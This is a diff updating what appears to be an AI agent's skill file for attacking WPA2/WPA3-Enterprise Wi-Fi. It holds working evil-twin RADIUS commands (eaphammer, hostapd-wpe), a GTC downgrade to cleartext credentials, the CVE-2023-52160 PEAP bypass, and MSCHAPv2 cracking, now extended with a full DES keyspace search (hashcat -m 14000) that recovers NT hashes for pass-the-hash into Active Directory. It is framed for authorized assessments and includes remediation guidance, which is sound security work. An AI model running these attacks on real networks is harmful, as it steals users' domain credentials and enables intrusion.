@@ -1,7 +1,7 @@
 ---
 name: godmode-wpa-enterprise
-description: "Attack WPA2/WPA3-Enterprise (802.1X/EAP) in authorized assessments: stand up an evil-twin RADIUS with hostapd-wpe or eaphammer to harvest EAP identities and MSCHAPv2 challenge/response (crack with hashcat -m 5500 / asleap / crack.sh), exploit missing or misconfigured server-certificate validation in PEAP and EAP-TTLS (incl. CVE-2023-52160 wpa_supplicant PEAP phase-2 bypass), force EAP-method (GTC) downgrade to capture cleartext credentials, and EAP-relay flows (wpa_sycophant). Covers the EAP-TLS vs PEAP/TTLS/GTC method matrix, client cert-validation abuse, NT-hash pass-the-hash pivot, and WPA3-Enterprise 192-bit considerations. Load when a target shows WPA2/WPA3 Enterprise (AUTH MGT, 802.1X) and you need to capture or crack EAP credentials. See arsenal.md and bypasses.md."
-version: "1.1.0"
+description: "Attack WPA2/WPA3-Enterprise (802.1X/EAP) in authorized assessments: stand up an evil-twin RADIUS with hostapd-wpe or eaphammer to harvest EAP identities and MSCHAPv2 challenge/response (crack with hashcat -m 5500 / asleap, or recover the NT hash with a DES keyspace search via hashcat -m 14000), exploit missing or misconfigured server-certificate validation in PEAP and EAP-TTLS (incl. CVE-2023-52160 wpa_supplicant PEAP phase-2 bypass), force EAP-method (GTC) downgrade to capture cleartext credentials, and EAP-relay flows (wpa_sycophant). Covers the EAP-TLS vs PEAP/TTLS/GTC method matrix, client cert-validation abuse, NT-hash pass-the-hash pivot, and WPA3-Enterprise 192-bit considerations. Load when a target shows WPA2/WPA3 Enterprise (AUTH MGT, 802.1X) and you need to capture or crack EAP credentials. See arsenal.md and bypasses.md."
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "WPA2/WPA3-Enterprise (802.1X/EAP) Wi-Fi"
@@ -68,9 +68,16 @@ sources:
   - title: "asleap — MSCHAPv2 / LEAP cracking"
     url: "https://github.com/joswr1ght/asleap"
     kind: tool
-  - title: "hashcat — mode 5500 NetNTLMv1 / MSCHAPv2"
-    url: "https://hashcat.net/wiki/doku.php?id=example_hashes"
+  - title: "hashcat — example hashes (5500 NetNTLMv1, 14000 DES, 27000 NetNTLMv1 (NT))"
+    url: "https://github.com/hashcat/hashcat/blob/master/docs/hashcat-example-hashes.md"
     kind: docs
+  - title: "Microsoft MSRC — Weaknesses in MS-CHAPv2 authentication (single DES 2^56; third key 2^16)"
+    url: "https://www.microsoft.com/en-us/msrc/blog/2012/08/weaknesses-in-ms-chapv2-authentication"
+    date: "2012-08-20"
+    kind: advisory
+  - title: "evilmog — ntlmv1-multi (MSCHAPv2/NTLMv1 to hashcat -m 14000, CT3 recovery)"
+    url: "https://github.com/evilmog/ntlmv1-multi"
+    kind: tool
   - title: "SpecterOps — Modern Wireless Tradecraft Pt I (EAP relay / evil twin)"
     url: "https://specterops.io/blog/2019/08/21/modern-wireless-attacks-pt-i-basic-rogue-ap-theory/"
     date: "2019-08"
@@ -90,9 +97,18 @@ sources:
     url: "https://sensepost.com/blog/2019/peap-relay-attacks-with-wpa_sycophant/"
     date: "2019"
     kind: research
-  - title: "crack.sh — DES/MSCHAPv2 NT-hash recovery"
-    url: "https://crack.sh/"
-    kind: tool
+  - title: "RFC 2759 — Microsoft PPP CHAP Extensions, Version 2"
+    url: "https://www.rfc-editor.org/rfc/rfc2759"
+    date: "2000-01"
+    kind: standard
+  - title: "Google Cloud / Mandiant — Releasing Net-NTLMv1 rainbow tables"
+    url: "https://cloud.google.com/blog/topics/threat-intelligence/net-ntlmv1-deprecation-rainbow-tables/"
+    date: "2026-01-15"
+    kind: research
+  - title: "OKIOK — An NTLMv1 hash, a hundred dollars and a dream (notes crack.sh has been down for years)"
+    url: "https://www.okiok.com/news/an-ntlmv1-hash-a-hundred-dollars-and-a-dream/"
+    date: "2024-04-22"
+    kind: research
 ---
 
 # WPA2/WPA3-Enterprise (802.1X/EAP) — Evil-Twin RADIUS & EAP Credential Capture
@@ -107,7 +123,7 @@ Enterprise Wi-Fi authenticates each user against a RADIUS server over an EAP met
 2. **If EAP-TLS (mutual certs):** no password to steal — pivot to cert/device theft or other vectors; evil-twin yields little.
 3. **If PEAP / EAP-TTLS (password-based):** stand up an **evil-twin RADIUS** (eaphammer/hostapd-wpe) cloning the SSID; rely on weak/absent **server-cert validation** on clients.
 4. **Capture** EAP identity + MSCHAPv2 challenge/response; or **force GTC downgrade** for cleartext.
-5. **Crack** MSCHAPv2 offline (`hashcat -m 5500` / `asleap`) — or use the DES/NT-hash weakness for a near-guaranteed break.
+5. **Crack** MSCHAPv2 offline (`hashcat -m 5500` / `asleap`) — or, when the password resists wordlists, run a full DES keyspace search (`hashcat -m 14000`) that recovers the NT hash whatever the password strength.
 6. **Prove impact** (valid domain creds) and **report** with remediation (cert pinning, EAP-TLS).
 
 ---
@@ -178,15 +194,26 @@ PEAP/EAP-TTLS with MSCHAPv2 yields a challenge/response you crack offline. MSCHA
 
 ```bash
 # hashcat: NetNTLMv1 / MSCHAPv2 == mode 5500
-hashcat -m 5500 mschap.hash rockyou.txt -r rules/best64.rule
+hashcat -m 5500 mschap.hash rockyou.txt -r rules/best66.rule
 
 # asleap: dictionary attack against MSCHAPv2/LEAP challenge-response
 asleap -C <challenge> -R <response> -W wordlist.txt
 
-# structural weakness: MSCHAPv2 reduces to recovering the NT hash via DES;
-# the third DES key has ~2^21 keyspace -> services like crack.sh can recover the NT hash
-# near-deterministically, after which the response is trivially matched.
+# structural weakness (Marlinspike/Hulton, DEF CON 20, 2012; MSRC 2012-08-20):
+#   the 16-byte NT hash is zero-padded to 21 bytes and split into three 7-byte DES keys.
+#   K1 and K2 are full 56-bit keys; K3 holds only the last 2 NT-hash bytes + 5 zero bytes,
+#   so K3 falls to a 2^16 search. All three keys encrypt the same 8-byte challenge hash,
+#   so one sweep of the 2^56 DES keyspace finds K1 and K2 together.
+# crack.sh, the old hosted service for this, has been down "for maintenance" since at least 2022 (OKIOK, 2024-04);
+#   run the DES search yourself (a full 2^56 search; OKIOK used rented multi-GPU cloud instances):
+ntlmv1-multi --mschapv2 '<capture in John MSCHAPv2 format>' --hashcat   # emits CT1/CT2 lines for -m 14000 and the CT3 part
+hashcat -m 14000 -a 3 -1 charsets/DES_full.charset --hex-charset des.txt ?1?1?1?1?1?1?1?1
+#   convert each cracked DES key with hashcat-utils deskey_to_ntlm.pl, add the CT3 bytes -> full NT hash
+# check a recovered or candidate NT hash against the capture (NT-hash "shucking"):
+hashcat -m 27000 mschap.hash nt-candidates.txt                                       # NetNTLMv1 / NetNTLMv1+ESS (NT)
 ```
+
+Mandiant's January 2026 Net-NTLMv1 rainbow tables do **not** apply here: they need the fixed challenge `1122334455667788` that Responder can force in SMB/HTTP NTLMv1, while the MSCHAPv2 challenge hash is SHA-1 over the client's random peer challenge, the authenticator challenge and the username (RFC 2759), so it differs per exchange.
 
 Recovering the password (or even just the **NT hash**) is often enough: the NT hash can be reused for domain auth (pass-the-hash) and the cleartext for anything password-based. Treat captured enterprise creds as a critical finding.
 
@@ -201,7 +228,7 @@ Recovering the password (or even just the **NT hash**) is often enough: the NT h
 
 ## Attack — CVE-2023-52160 (wpa_supplicant PEAP phase-2 bypass)
 
-Disclosed Feb 2024 (Top10VPN / Beniamini & Oren), **CVE-2023-52160** affects `wpa_supplicant` **through 2.10**. When a client is configured for PEAP **without verifying the RADIUS server's TLS certificate** (the common BYOD/manual-profile misconfig), an evil-twin AP can skip phase-2 entirely by sending an **EAP-TLV Success** packet — the supplicant treats the session as authenticated and **associates to the rogue AP with no credentials exchanged**. The attacker doesn't even need to harvest/crack MSCHAPv2; they get the victim onto their network (traffic interception, captive-portal cred phishing, onward attack) for free.
+Disclosed Feb 2024 by Mathy Vanhoef and Héloïse Gollier with Top10VPN, **CVE-2023-52160** affects `wpa_supplicant` **through 2.10**. When a client is configured for PEAP **without verifying the RADIUS server's TLS certificate** (the common BYOD/manual-profile misconfig), an evil-twin AP can skip phase-2 entirely by sending an **EAP-TLV Success** packet — the supplicant treats the session as authenticated and **associates to the rogue AP with no credentials exchanged**. The attacker doesn't even need to harvest/crack MSCHAPv2; they get the victim onto their network (traffic interception, captive-portal cred phishing, onward attack) for free.
 
 ```bash
 # Pre-req: target is Android/Linux wpa_supplicant <=2.10 with PEAP and no CA/server-name pinned.
@@ -211,7 +238,7 @@ Disclosed Feb 2024 (Top10VPN / Beniamini & Oren), **CVE-2023-52160** affects `wp
 tshark -r cap.pcapng -Y "eap.code==3" -T fields -e eap.type   # EAP-Success/TLV before MSCHAPv2 = bypass
 ```
 
-This is the strongest reason to pin **both** the CA and the RADIUS server name on every client — unverified-cert PEAP is now a direct association bypass, not merely a cred-capture risk. (The sibling **CVE-2023-52161** hit Intel's iNet Wireless Daemon AP mode.)
+This is the strongest reason to pin **both** the CA and the RADIUS server name on every client — unverified-cert PEAP is now a direct association bypass, not merely a cred-capture risk. (The sibling **CVE-2023-52161** hit Intel's iNet Wireless Daemon (iwd) AP mode; fixed in iwd 2.14.)
 
 ---
 
@@ -238,7 +265,7 @@ sudo hostapd-wpe /etc/hostapd-wpe/hostapd-wpe.conf                    # logs use
 # --- 4. crack captured MSCHAPv2 (NT-hash reduces to one DES block) ---
 hashcat -m 5500 mschap.hash rockyou.txt -r rules/best66.rule         # NetNTLMv1/MSCHAPv2
 asleap -C <challenge> -R <response> -W rockyou.txt
-#   crack.sh recovers the NT hash near-deterministically (~2^21 third-DES keyspace) -> pass-the-hash into AD
+#   strong password? full DES search: ntlmv1-multi --mschapv2 ... then hashcat -m 14000 -> NT hash -> pass-the-hash into AD
 ```
 
 ---
@@ -248,12 +275,12 @@ asleap -C <challenge> -R <response> -W rockyou.txt
 | Date | Technique / CVE | Applies to | Notes |
 |---|---|---|---|
 | 2024-02 | **CVE-2023-52160 — wpa_supplicant PEAP phase-2 bypass** | `wpa_supplicant` ≤2.10, PEAP, **no cert validation** | evil-twin returns EAP-TLV Success before phase-2 → victim **associates with no creds exchanged**. Android/Linux. CVSS 6.5. ([NVD](https://nvd.nist.gov/vuln/detail/CVE-2023-52160)) |
-| 2024-02 | **CVE-2023-52161 — iNet Wireless Daemon (iwd) AP** | Linux iwd acting as AP | sibling disclosure; lets an attacker join a protected network. Patch iwd ≥2.13. |
+| 2024-02 | **CVE-2023-52161 — iNet Wireless Daemon (iwd) AP** | Linux iwd acting as AP | sibling disclosure; lets an attacker join a protected network by sending Msg4/4 with an all-zero key. Fixed in iwd 2.14. |
 | 2024-05 | **SSID Confusion (CVE-2023-52424)** also lists 802.1X/EAP/Mesh | enterprise clients | SSID not bound to key derivation — lure/downgrade aid |
 | ongoing | **EAP relay** (wpa_sycophant + hostapd-mana) | PEAP/TTLS where creds can't be cracked | relay the victim's inner auth live to the real AP to authenticate the attacker — no cracking needed. SensePost. |
 | ongoing | **GTC downgrade** to cleartext creds | PEAP/TTLS clients that accept GTC | eaphammer `--negotiate gtc-downgrade`; upstream hostapd structural fix not planned |
 | ongoing | **Evil-twin RADIUS cred harvest** (eaphammer/hostapd-wpe) | clients not validating server cert | the dominant enterprise attack; relies on client misconfig |
-| ongoing | **MSCHAPv2 → NT hash** recovery (DES weakness) | any PEAP/TTLS-MSCHAPv2 capture | hashcat -m 5500 / asleap / crack.sh (~2^21 third-DES block); NT-hash reuse = pass-the-hash into AD |
+| ongoing | **MSCHAPv2 → NT hash** recovery (DES weakness) | any PEAP/TTLS-MSCHAPv2 capture | hashcat -m 5500 / asleap (wordlist); hashcat -m 14000 full 2^56 DES search for K1+K2, 2^16 for K3 (crack.sh service offline); NT-hash reuse = pass-the-hash into AD |
 | ongoing | **WPA3-Enterprise + mandatory cert validation** closes evil-twin | WPA3-Ent / 6 GHz | expect evil-twin to fail where properly deployed |
 
 Verify any CVE/version claim against vendor/NVD advisories before reporting.
@@ -291,7 +318,7 @@ Each enterprise control mapped to the technique that beats it (or that it defeat
 
 - **Prefer EAP-TLS** (mutual certificates) — removes the password and the phishable server-trust decision.
 - **If using PEAP/EAP-TTLS, enforce strict server-certificate validation on every client via managed profiles**: pin the **CA** *and* the **RADIUS server name/subject**, and **disable the user's ability to accept unknown certs**. This single control defeats evil-twin RADIUS — and is now also what stops the **CVE-2023-52160** PEAP association bypass (unverified-cert PEAP is a direct bypass, not just a cred-capture risk).
-- **Patch `wpa_supplicant` to >2.10** (and `iwd` ≥2.13 for CVE-2023-52161) on managed Linux/Android endpoints so the phase-2 bypass is closed even if a profile is misconfigured.
+- **Patch `wpa_supplicant` to >2.10** (and `iwd` ≥2.14 for CVE-2023-52161) on managed Linux/Android endpoints so the phase-2 bypass is closed even if a profile is misconfigured.
 - **Disable weak inner methods** (no EAP-GTC, no PAP) to stop downgrade-to-cleartext; use MSCHAPv2 only behind validated TLS, or move to EAP-TLS.
 - **Use a dedicated, private CA** for RADIUS (not a public CA the attacker can mimic).
 - **WPA3-Enterprise + PMF required**; enforce PMF on WPA2-Enterprise where supported.
@@ -308,7 +335,7 @@ tshark -r cap.pcapng -Y "eap" -T fields -e eap.type -e eap.identity
 # 3. force cleartext via GTC downgrade
 ./eaphammer -i wlan0 --channel <CH> --auth wpa-eap --essid "CorpWiFi" --creds --negotiate gtc-downgrade
 # 4. crack captured MSCHAPv2
-hashcat -m 5500 mschap.hash rockyou.txt -r rules/best64.rule
+hashcat -m 5500 mschap.hash rockyou.txt -r rules/best66.rule
 asleap -C <challenge> -R <response> -W wordlist.txt
 # 5. EAP-TLS target -> no password; pivot (cert/endpoint). Report cert-validation posture.
 ```
@@ -329,10 +356,14 @@ asleap -C <challenge> -R <response> -W wordlist.txt
 - eaphammer project — https://github.com/s0lst1c3/eaphammer
 - hostapd-wpe — https://github.com/OpenSecurityResearch/hostapd-wpe
 - asleap — https://github.com/joswr1ght/asleap
-- hashcat example hashes (mode 5500) — https://hashcat.net/wiki/doku.php?id=example_hashes
+- hashcat example hashes (5500, 14000, 27000) — https://github.com/hashcat/hashcat/blob/master/docs/hashcat-example-hashes.md
+- Microsoft MSRC — Weaknesses in MS-CHAPv2 authentication (2012-08-20) — https://www.microsoft.com/en-us/msrc/blog/2012/08/weaknesses-in-ms-chapv2-authentication
+- ntlmv1-multi (MSCHAPv2 to -m 14000) — https://github.com/evilmog/ntlmv1-multi
+- RFC 2759 — MS-CHAPv2 (ChallengeHash, ChallengeResponse) — https://www.rfc-editor.org/rfc/rfc2759
+- Google/Mandiant — Net-NTLMv1 rainbow tables (2026-01-15) — https://cloud.google.com/blog/topics/threat-intelligence/net-ntlmv1-deprecation-rainbow-tables/
 - SpecterOps — Modern Wireless Attacks Pt I — https://specterops.io/blog/2019/08/21/modern-wireless-attacks-pt-i-basic-rogue-ap-theory/
 - CVE-2023-52160 (PEAP phase-2 bypass) — https://nvd.nist.gov/vuln/detail/CVE-2023-52160 · Top10VPN research — https://www.top10vpn.com/research/wifi-vulnerabilities/
 - SensePost — PEAP relay with wpa_sycophant — https://sensepost.com/blog/2019/peap-relay-attacks-with-wpa_sycophant/
-- crack.sh — DES/MSCHAPv2 NT-hash recovery — https://crack.sh/
+- OKIOK (2024-04-22), notes crack.sh has been down for years — https://www.okiok.com/news/an-ntlmv1-hash-a-hundred-dollars-and-a-dream/
 - HackTricks — Pentesting Wifi — https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-wifi
 - Full command arsenal: [`arsenal.md`](arsenal.md) · Enterprise-specific bypass/OPSEC: [`bypasses.md`](bypasses.md)
